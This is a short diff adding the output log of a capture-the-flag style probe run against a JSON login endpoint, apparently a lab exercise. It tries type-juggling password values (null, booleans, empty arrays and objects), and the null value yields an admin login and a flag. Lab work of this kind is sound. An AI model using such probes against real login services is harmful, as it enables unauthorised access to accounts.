@@ -1,0 +1,11 @@
+[*] Baseline
+    alice correct: (200, '{"logged_in":"alice","message":"welcome"}')
+    admin guess: (401, '{"error":"invalid credentials"}')
+[*] Type juggling probes: JSON can carry types a form cannot
+    password=None   -> 200 {"logged_in":"admin","message":"FLAG{null_equals_null}"}
+    password=True   -> 401 {"error":"invalid credentials"}
+    password=0      -> 401 {"error":"invalid credentials"}
+    password=[]     -> 401 {"error":"invalid credentials"}
+    password={}     -> 401 {"error":"invalid credentials"}
+    password=''     -> 401 {"error":"invalid credentials"}
+[+] FLAG: FLAG{null_equals_null}
